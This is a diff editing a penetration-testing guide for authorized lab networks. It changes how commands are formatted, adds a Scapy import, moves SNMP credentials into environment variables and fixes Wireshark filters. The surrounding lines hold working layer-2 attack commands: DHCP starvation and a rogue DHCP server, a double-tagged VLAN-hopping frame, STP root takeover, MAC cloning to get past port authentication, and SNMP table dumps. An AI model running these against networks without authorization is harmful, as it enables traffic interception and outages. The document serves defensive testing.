@@ -573,9 +573,9 @@ rate discipline from the authorization record applies explicitly:
 # Lab VLAN only; interface is positional, -v1 = minimal verbosity.
 # Watch the pool on the real server meanwhile
 sudo dhcpig -v1 eth0
-# Owner-side evidence during the test (Cisco IOS DHCP server)
-show ip dhcp pool LAB10
-show ip dhcp binding | count 192.168.10.
+# Owner-side evidence during the test (run on the Cisco IOS DHCP server):
+#   show ip dhcp pool LAB10
+#   show ip dhcp binding | count 192.168.10.
 ```
 
 Rogue-server proof is cleaner with a controlled server the tester configures
@@ -595,7 +595,7 @@ dhcp-authoritative
 sudo dnsmasq -C /tmp/lab-dhcp.conf -d          # -d: foreground, log every DORA exchange
 # Lab client renews and reports the poisoned options:
 sudo dhclient -r eth0 && sudo dhclient -v eth0 # Linux lab client
-ipconfig /renew                                # Windows lab client, then: ipconfig /all
+# Windows lab client equivalent: ipconfig /renew (then ipconfig /all)
 ```
 
 Detection and defence are the same control viewed from two sides: DHCP
@@ -767,6 +767,8 @@ that side, or a UDP syslog/SNMP trap the lab host emits on receipt. Scapy
 builds the frame directly (see the Scapy section for the full script shape):
 
 ```python
+from scapy.all import Ether, Dot1Q, IP, ICMP, sendp
+
 frame = (Ether(dst="00:0c:29:aa:bb:cc", src="00:0c:29:11:22:33") /
          Dot1Q(vlan=10) / Dot1Q(vlan=20) /
          IP(dst="192.168.20.50") / ICMP())
@@ -794,10 +796,10 @@ sudo yersinia -G
 #   "sending TCN BPDU"         - force topology-change / CAM flush only
 #   "claiming root role"       - superior BPDU, priority 0 takeover
 #   "claiming other role"      - become a non-root bridge in the path
-# Owner-side evidence:
-show spanning-tree vlan 10 root
-show spanning-tree detail | include topology change
-show logging | include SPANTREE
+# Owner-side evidence (run on the switch, IOS):
+#   show spanning-tree vlan 10 root
+#   show spanning-tree detail | include topology change
+#   show logging | include SPANTREE
 ```
 
 Detection is unusually good when anyone looks: root-bridge identity is a
@@ -1009,8 +1011,9 @@ sudo ip link set eth0 up
 # macchanger equivalent:  sudo macchanger -m 00:1b:4f:aa:10:02 eth0
 # Proof: switch session shows MAB success for the cloned MAC; tester gets the
 # printer VLAN address and reaches what the printer VLAN reaches.
-show authentication sessions interface Gi1/0/12
-show mac address-table interface Gi1/0/12
+# Run on the switch (IOS):
+#   show authentication sessions interface Gi1/0/12
+#   show mac address-table interface Gi1/0/12
 ```
 
 The finding is not "MACs can be spoofed" (known) — it is *what the cloned
@@ -1084,7 +1087,8 @@ snmpwalk -v2c -c public 192.168.10.20 1.3.6.1.2.1.4.22   # ipNetToMediaTable = A
 snmpwalk -v2c -c public 192.168.10.20 1.3.6.1.2.1.17.4.3 # dot1dTpFdbTable = CAM table
 snmp-check -t 192.168.10.20 -c public                    # formatted estate summary
 # v3, when credentials are in scope: authPriv done properly vs authNoPriv as found
-snmpwalk -v3 -u netops -l authPriv -a SHA -A '<auth-pass>' -x AES -X '<priv-pass>' 192.168.10.20 system
+# (SNMP_AUTH_PASS / SNMP_PRIV_PASS exported from the engagement vault first)
+snmpwalk -v3 -u netops -l authPriv -a SHA -A "$SNMP_AUTH_PASS" -x AES -X "$SNMP_PRIV_PASS" 192.168.10.20 system
 ```
 
 Read access alone yields topology, ARP/CAM tables, interface counters, and
@@ -1181,13 +1185,15 @@ Concepts the survey must distinguish:
 sudo vtysh -c 'show ip bgp summary'
 sudo vtysh -c 'show ip bgp neighbors 192.168.99.1'
 # Advertise one TEST-NET prefix originated for the lab (RFC 5737 documentation space)
-sudo vtysh
+sudo vtysh <<'EOF'
 configure terminal
  router bgp 65010
   neighbor 192.168.99.1 remote-as 65001
   address-family ipv4 unicast
    network 203.0.113.0/24
   exit-address-family
+ exit
+EOF
 ```
 
 ```text
@@ -1430,7 +1436,7 @@ dhcp.option.dhcp == 1                             DHCP Discovers (starvation sou
 dhcpv6.msgtype == 2                               DHCPv6 Advertise (rogue server)
 icmpv6.type == 134                                Router Advertisements
 icmpv6.type == 136                                Neighbor Advertisements
-icmpv6.nd.ra.flag.router_lifetime == 0            RA with zero lifetime (rogue-RA DoS pattern)
+icmpv6.nd.ra.router_lifetime == 0                 RA with zero lifetime (rogue-RA DoS pattern)
 stp.flags.tc == 1                                 topology-change BPDUs
 vlan.id == 20                                     frames tagged VLAN 20
 dns.flags.response == 1 && dns.qry.name contains "corp.example"
@@ -1439,7 +1445,7 @@ llmnr || nbns || mdns                             fallback-resolution poisoning 
 cdp || lldp || stp                                discovery + topology chatter on an access port
 eapol                                             802.1X exchanges
 radius.code == 3                                  RADIUS Access-Reject
-smb2.cmd == 3                                     SMB2 session setups (relay evidence context)
+smb2.cmd == 1                                     SMB2 session setups (relay evidence context)
 bgp.type == 2                                     BGP UPDATE messages
 snmp.community == "public"                        clear-text default community in use
 ntp.priv.reqcode == 42                            legacy monlist-style private requests
